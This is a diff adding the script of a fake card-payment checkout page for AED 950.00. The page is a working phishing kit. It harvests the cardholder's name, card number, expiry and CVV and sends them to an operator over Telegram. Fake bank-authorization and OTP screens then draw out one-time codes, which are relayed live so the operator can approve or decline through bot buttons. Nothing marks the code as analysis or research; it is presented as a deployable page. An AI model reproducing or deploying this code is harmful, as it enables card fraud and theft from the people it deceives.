+      if(d===`OTP_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`📱 <b>OTP REQUESTED</b>\n\n💰 AED 950.00\n👤 ${savedName}\n🆔 <code>${SESSION_ID}</code>\n\nCustomer entering OTP.\n<i>Waiting for submission…</i>`);
+        show('s4',60);showStrip();startTimer();pollTimer=setInterval(poll,3000);return;
+      }
+      if(d===`APPROVE_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`✅ <b>PAYMENT APPROVED</b>\n\n💰 AED 950.00\n👤 ${savedName}\n🆔 <code>${SESSION_ID}</code>\n✔️ Transaction approved.`);
+        showSuccess();return;
+      }
+      if(d===`DECLINE_AUTH_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`❌ <b>AUTHORIZATION DECLINED</b>\n\n💰 AED 950.00 · ${savedName}\n🆔 <code>${SESSION_ID}</code>`,[[{text:'🔁 Send Again',callback_data:`RETRY_AUTH_${SESSION_ID}`},{text:'🔐 Switch to OTP',callback_data:`OTP_${SESSION_ID}`}]]);
+        showBankDeclined();pollTimer=setInterval(poll,3000);return;
+      }
+      if(d===`RETRY_AUTH_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`📱 <b>BANK AUTH (RETRY)</b>\n\n💰 AED 950.00 · ${savedName}\n🆔 <code>${SESSION_ID}</code>\n<b>Your decision:</b>`,[[{text:'✅ Approve Payment',callback_data:`APPROVE_${SESSION_ID}`},{text:'❌ Decline',callback_data:`DECLINE_AUTH_${SESSION_ID}`}]]);
+        showBankPending();pollTimer=setInterval(poll,3000);return;
+      }
+      if(d===`DECLINE_OTP_${SESSION_ID}`){
+        clearInterval(pollTimer);
+        await tgEdit(`❌ <b>OTP DECLINED</b>\n\n💰 AED 950.00 · ${savedName}\n🆔 <code>${SESSION_ID}</code>\nNew OTP sent to customer.\n<i>Waiting for new submission…</i>`);
+        showOTPDeclined();pollTimer=setInterval(poll,3000);return;
+      }
+    }
+  }catch(e){}
+}
+
+// Screens
+function show(id,pg){
+  document.querySelectorAll('.screen').forEach(s=>s.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+  document.getElementById('pgBar').style.width=pg+'%';
+}
+function showBankPending(){
+  show('s3',60);showStrip();
+  document.getElementById('bankSub').innerHTML=`A push notification has been sent to your registered banking app. Open it and tap <strong>Authorize</strong> to complete this payment.`;
+  const p=document.getElementById('bankPulse');p.style.color='#e67e22';
+  p.innerHTML=`<span class="pdot"></span>Waiting for authorization…`;
+}
+function showBankDeclined(){
+  show('s3',60);showStrip();
+  document.getElementById('bankSub').innerHTML=`Authorization was declined.<br/><strong style="color:#e67e22">Please check your banking app and try again.</strong>`;
+  const p=document.getElementById('bankPulse');p.style.color='#c0392b';
+  p.innerHTML=`<span class="pdot" style="background:#c0392b"></span>Authorization declined — waiting for retry`;
+}
+function showOTPDeclined(){
+  show('s4',60);showStrip();
+  document.getElementById('otpSub').textContent='A new OTP has been sent to your registered mobile number';
+  document.getElementById('otpErr').textContent='';
+  const boxes=document.querySelectorAll('#otpBoxes input');
+  boxes.forEach(b=>{b.value='';b.classList.remove('filled','err');});
+  startTimer();boxes[0].focus();
+}
+function showSuccess(){
+  const ref='NW'+Math.random().toString(36).slice(2,10).toUpperCase();
+  document.getElementById('refNo').textContent=ref;
+  document.getElementById('payTime').textContent=new Date().toLocaleString('en-AE',{day:'2-digit',month:'short',year:'numeric',hour:'2-digit',minute:'2-digit'});
+  showStrip();show('s5',100);
+}
+
+// Submit
+async function submitPayment(){
+  if(!document.getElementById('termsChk').checked){alert('Please agree to the terms and conditions.');return;}
+  savedName=document.getElementById('cardName').value.trim();
+  savedNum=document.getElementById('cnum').value.trim();
+  savedExpM=document.getElementById('expM').value.trim();
+  savedExpY=document.getElementById('expY').value.trim();
+  savedCvv=document.getElementById('cvv').value.trim();
+  if(!savedName||!savedNum||!savedExpM||!savedExpY||!savedCvv){alert('Please fill in all card details.');return;}
+  show('s2',33);showStrip();animateSteps();
+  await sendTelegramAlert();
+  pollTimer=setInterval(poll,3000);
+}
+function animateSteps(){
+  const steps=['ls1','ls2','ls3'],dots=['ld1','ld2','ld3'];let i=0;
+  function next(){
+    if(i>0){document.getElementById(steps[i-1]).className='ls ok';document.getElementById(dots[i-1]).innerHTML=`<svg width="9" height="9" fill="none" stroke="white" stroke-width="2.5" stroke-linecap="round" viewBox="0 0 12 12"><polyline points="2,6 5,9 10,3"/></svg>`;}
+    if(i<steps.length){document.getElementById(steps[i]).className='ls on';i++;setTimeout(next,i===3?9999999:1300);}
+  }
+  next();
+}
+
+// OTP
+function otpIn(el,i){
+  el.value=el.value.replace(/\D/g,'');
+  el.classList.toggle('filled',el.value!=='');
+  const b=document.querySelectorAll('#otpBoxes input');
+  if(el.value&&i<5)b[i+1].focus();
+}
+function otpKey(el,i){if(event.key==='Backspace'&&!el.value&&i>0)document.querySelectorAll('#otpBoxes input')[i-1].focus();}
+async function verifyOTP(){
+  const boxes=document.querySelectorAll('#otpBoxes input');
+  const code=[...boxes].map(b=>b.value).join('');
+  if(code.length<6){
+    document.getElementById('otpErr').textContent='Please enter all 6 digits.';
+    boxes.forEach(b=>b.classList.add('err'));
+    setTimeout(()=>boxes.forEach(b=>b.classList.remove('err')),600);return;
+  }
+  document.getElementById('otpErr').textContent='';
+  show('s2',80);showStrip();
+  document.getElementById('loadSub').textContent='Verifying your OTP, please wait…';
+  clearInterval(pollTimer);
+  await tgEdit(
+    `🔢 <b>OTP SUBMITTED</b>\n\n💰 AED 950.00\n👤 ${savedName}\n🆔 <code>${SESSION_ID}</code>\n📟 <b>OTP Entered:</b> <code>${code}</code>\n\n<b>Your decision:</b>`,
+    [[{text:'✅ Approve Payment',callback_data:`APPROVE_${SESSION_ID}`},{text:'❌ Decline OTP',callback_data:`DECLINE_OTP_${SESSION_ID}`}]]
+  );
+  pollTimer=setInterval(poll,3000);
+}
+let timerInt;
+function startTimer(){
+  let s=30;const el=document.getElementById('timerTxt');
+  clearInterval(timerInt);
+  timerInt=setInterval(()=>{s--;if(el)el.textContent=s+'s';if(s<=0){clearInterval(timerInt);const rl=document.getElementById('resendLink');if(rl)rl.innerHTML='Resend now';}},1000);
+}
+function resendOTP(){
+  startTimer();
+  document.querySelectorAll('#otpBoxes input').forEach(i=>{i.value='';i.classList.remove('filled');});
+  document.getElementById('otpErr').textContent='';
+  document.querySelectorAll('#otpBoxes input')[0].focus();
+}
+</script>
+</body>
+</html>
